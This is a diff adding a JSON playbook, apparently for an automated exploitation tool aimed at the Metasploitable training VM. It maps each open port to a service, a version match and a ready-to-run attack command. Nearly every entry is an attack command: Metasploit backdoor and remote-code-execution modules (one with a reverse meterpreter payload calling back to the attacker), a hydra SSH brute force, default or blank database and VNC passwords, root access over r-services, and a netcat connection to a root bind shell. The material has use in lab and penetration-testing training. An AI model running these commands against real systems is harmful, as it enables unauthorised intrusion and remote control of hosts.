@@ -1,0 +1,346 @@
+{
+  "21": {
+    "service": "FTP",
+    "versions": ["vsftpd 2.3.4"],
+    "findings": [
+      {
+        "name": "vsftpd 2.3.4 Backdoor",
+        "match": "vsftpd\\s*2\\.3\\.4",
+        "severity": "High",
+        "action": "msf",
+        "module": "exploit/unix/ftp/vsftpd_234_backdoor",
+        "payload": "cmd/unix/interact",
+        "opts": {},
+        "command": "msfconsole -q -x \"use exploit/unix/ftp/vsftpd_234_backdoor; set RHOSTS {target}; run\""
+      }
+    ]
+  },
+  "22": {
+    "service": "SSH",
+    "versions": ["OpenSSH 5.3p1", "OpenSSH 4.3p2"],
+    "findings": [
+      {
+        "name": "Weak SSH Credentials",
+        "match": "openssh|ssh",
+        "severity": "Medium",
+        "action": "connect",
+        "client": ["ssh", "{user}@{target}"],
+        "command": "hydra -l user -P /usr/share/wordlists/rockyou.txt ssh://{target}"
+      }
+    ]
+  },
+  "23": {
+    "service": "Telnet",
+    "versions": ["Linux telnetd"],
+    "findings": [
+      {
+        "name": "Default Telnet Credentials (msfadmin/msfadmin)",
+        "match": "telnet",
+        "severity": "Medium",
+        "action": "connect",
+        "client": ["telnet", "{target}"],
+        "command": "telnet {target}   # try msfadmin/msfadmin or root/(blank)"
+      }
+    ]
+  },
+  "25": {
+    "service": "SMTP",
+    "versions": ["Postfix smtpd"],
+    "findings": [
+      {
+        "name": "SMTP VRFY User Enumeration",
+        "match": "smtp|postfix",
+        "severity": "Low",
+        "action": "probe",
+        "command": "nc {target} 25   # then: VRFY root / VRFY msfadmin"
+      }
+    ]
+  },
+  "53": {
+    "service": "DNS",
+    "versions": ["ISC BIND 9.4.2"],
+    "findings": [
+      {
+        "name": "BIND Zone Transfer",
+        "match": "bind|domain",
+        "severity": "Low",
+        "action": "note",
+        "command": "dig axfr @{target} <domain>"
+      }
+    ]
+  },
+  "80": {
+    "service": "HTTP",
+    "versions": ["Apache httpd 2.2.8"],
+    "findings": [
+      {
+        "name": "Apache HTTP Service Enumeration",
+        "match": "apache|http",
+        "severity": "Medium",
+        "action": "connect",
+        "client": ["curl", "-sS", "-i", "http://{target}:{port}/"],
+        "command": "curl -I http://{target}:80/\ncurl http://{target}:80/twiki/\ncurl http://{target}:80/phpMyAdmin/"
+      }
+    ]
+  },
+  "111": {
+    "service": "RPCbind",
+    "versions": ["rpcbind 2"],
+    "findings": [
+      {
+        "name": "RPC / NFS Enumeration",
+        "match": "rpcbind|nfs|portmapper",
+        "severity": "Low",
+        "action": "note",
+        "command": "rpcinfo -p {target}\nshowmount -e {target}"
+      }
+    ]
+  },
+  "139": {
+    "service": "Samba",
+    "versions": ["Samba smbd 3.0.20"],
+    "findings": [
+      {
+        "name": "SMB Null Session / Anonymous Shares",
+        "match": "samba|netbios|smb",
+        "severity": "High",
+        "action": "smb",
+        "command": "smbclient -L //{target} -N"
+      },
+      {
+        "name": "Samba usermap_script Command Execution",
+        "match": "samba\\s*3\\.0\\.2\\d",
+        "severity": "High",
+        "action": "msf",
+        "module": "exploit/multi/samba/usermap_script",
+        "payload": "cmd/unix/bind_perl",
+        "opts": {},
+        "command": "msfconsole -q -x \"use exploit/multi/samba/usermap_script; set RHOSTS {target}; run\""
+      }
+    ]
+  },
+  "445": {
+    "service": "Samba",
+    "versions": ["Samba smbd 3.0.20"],
+    "findings": [
+      {
+        "name": "SMB Null Session / Anonymous Shares",
+        "match": "samba|netbios|smb|microsoft-ds",
+        "severity": "High",
+        "action": "smb",
+        "command": "smbclient -L //{target} -N"
+      },
+      {
+        "name": "Samba usermap_script Command Execution",
+        "match": "samba\\s*3\\.0\\.2\\d",
+        "severity": "High",
+        "action": "msf",
+        "module": "exploit/multi/samba/usermap_script",
+        "payload": "cmd/unix/bind_perl",
+        "opts": {},
+        "command": "msfconsole -q -x \"use exploit/multi/samba/usermap_script; set RHOSTS {target}; run\""
+      }
+    ]
+  },
+  "512": {
+    "service": "Rexec",
+    "versions": ["netkit-rsh rexecd"],
+    "findings": [
+      {
+        "name": "r-services Trust Abuse (rexec)",
+        "match": "exec|rexec",
+        "severity": "Medium",
+        "action": "note",
+        "command": "rexec -l root -p '' {target} id"
+      }
+    ]
+  },
+  "513": {
+    "service": "Rlogin",
+    "versions": ["netkit-rsh rlogind"],
+    "findings": [
+      {
+        "name": "r-services Trust Abuse (rlogin)",
+        "match": "login|rlogin",
+        "severity": "Medium",
+        "action": "connect",
+        "client": ["rlogin", "-l", "root", "{target}"],
+        "command": "rlogin -l root {target}"
+      }
+    ]
+  },
+  "514": {
+    "service": "Rsh",
+    "versions": ["netkit-rsh rshd"],
+    "findings": [
+      {
+        "name": "r-services Trust Abuse (rsh)",
+        "match": "shell|rsh|tcpwrapped",
+        "severity": "Medium",
+        "action": "note",
+        "command": "rsh -l root {target} id"
+      }
+    ]
+  },
+  "1099": {
+    "service": "RMI",
+    "versions": ["GNU Classpath grmiregistry"],
+    "findings": [
+      {
+        "name": "Java RMI Registry Remote Class Loading",
+        "match": "rmi|java",
+        "severity": "High",
+        "action": "msf",
+        "module": "exploit/multi/misc/java_rmi_server",
+        "payload": "java/meterpreter/reverse_tcp",
+        "opts": {},
+        "command": "msfconsole -q -x \"use exploit/multi/misc/java_rmi_server; set RHOSTS {target}; set LHOST {lhost}; run\""
+      }
+    ]
+  },
+  "1524": {
+    "service": "Bindshell",
+    "versions": ["Metasploitable root shell"],
+    "findings": [
+      {
+        "name": "Root Bind Shell (backdoor already open)",
+        "match": "bindshell|shell|root|metasploitable",
+        "severity": "High",
+        "action": "connect",
+        "client": ["nc", "{target}", "{port}"],
+        "command": "nc {target} 1524   # drops straight into a root shell"
+      }
+    ]
+  },
+  "2049": {
+    "service": "NFS",
+    "versions": ["nfs 2-4"],
+    "findings": [
+      {
+        "name": "NFS Export Misconfiguration",
+        "match": "nfs",
+        "severity": "Medium",
+        "action": "note",
+        "command": "showmount -e {target}\nmount -t nfs {target}:/ /mnt/nfs -o nolock"
+      }
+    ]
+  },
+  "2121": {
+    "service": "FTP",
+    "versions": ["ProFTPD 1.3.1"],
+    "findings": [
+      {
+        "name": "ProFTPD 1.3.1 (check anonymous / known CVEs)",
+        "match": "proftpd",
+        "severity": "Medium",
+        "action": "connect",
+        "client": ["ftp", "{target}", "{port}"],
+        "command": "ftp {target} 2121   # test anonymous login"
+      }
+    ]
+  },
+  "3306": {
+    "service": "MySQL",
+    "versions": ["MySQL 5.0.51a"],
+    "findings": [
+      {
+        "name": "MySQL root with blank password",
+        "match": "mysql",
+        "severity": "Medium",
+        "action": "connect",
+        "client": ["mysql", "-h", "{target}", "-P", "{port}", "-u", "root"],
+        "command": "mysql -h {target} -u root   # blank password"
+      }
+    ]
+  },
+  "3632": {
+    "service": "DistCC",
+    "versions": ["distccd v1"],
+    "findings": [
+      {
+        "name": "distccd Remote Code Execution",
+        "match": "distcc",
+        "severity": "High",
+        "action": "msf",
+        "module": "exploit/unix/misc/distcc_exec",
+        "payload": "cmd/unix/bind_perl",
+        "opts": {},
+        "command": "msfconsole -q -x \"use exploit/unix/misc/distcc_exec; set RHOSTS {target}; run\""
+      }
+    ]
+  },
+  "5432": {
+    "service": "PostgreSQL",
+    "versions": ["PostgreSQL DB 8.3.0 - 8.3.7"],
+    "findings": [
+      {
+        "name": "PostgreSQL default credentials (postgres/postgres)",
+        "match": "postgresql|postgres",
+        "severity": "Medium",
+        "action": "connect",
+        "client": ["psql", "-h", "{target}", "-p", "{port}", "-U", "postgres"],
+        "env": {"PGPASSWORD": "postgres"},
+        "command": "PGPASSWORD=postgres psql -h {target} -U postgres"
+      }
+    ]
+  },
+  "5900": {
+    "service": "VNC",
+    "versions": ["VNC protocol 3.3"],
+    "findings": [
+      {
+        "name": "VNC weak password (password)",
+        "match": "vnc",
+        "severity": "High",
+        "action": "connect",
+        "client": ["vncviewer", "{target}:{port}"],
+        "command": "vncviewer {target}:5900   # password: password"
+      }
+    ]
+  },
+  "6667": {
+    "service": "IRC",
+    "versions": ["UnrealIRCd"],
+    "findings": [
+      {
+        "name": "UnrealIRCd 3.2.8.1 Backdoor",
+        "match": "unreal|irc",
+        "severity": "High",
+        "action": "msf",
+        "module": "exploit/unix/irc/unreal_ircd_3281_backdoor",
+        "payload": "cmd/unix/bind_perl",
+        "opts": {},
+        "command": "msfconsole -q -x \"use exploit/unix/irc/unreal_ircd_3281_backdoor; set RHOSTS {target}; run\""
+      }
+    ]
+  },
+  "8009": {
+    "service": "AJP",
+    "versions": ["Apache Jserv (Protocol v1.3)"],
+    "findings": [
+      {
+        "name": "Tomcat AJP Connector",
+        "match": "ajp|jserv",
+        "severity": "Low",
+        "action": "note",
+        "command": "nmap -p8009 --script ajp-methods {target}"
+      }
+    ]
+  },
+  "8180": {
+    "service": "HTTP",
+    "versions": ["Apache Tomcat/Coyote JSP engine 1.1"],
+    "findings": [
+      {
+        "name": "Tomcat Manager Default Credentials (tomcat/tomcat)",
+        "match": "tomcat|coyote",
+        "severity": "High",
+        "action": "msf",
+        "module": "exploit/multi/http/tomcat_mgr_deploy",
+        "payload": "java/jsp_shell_bind_tcp",
+        "opts": {"HttpUsername": "tomcat", "HttpPassword": "tomcat", "RPORT": "8180"},
+        "command": "curl -u tomcat:tomcat http://{target}:8180/manager/html"
+      }
+    ]
+  }
+}
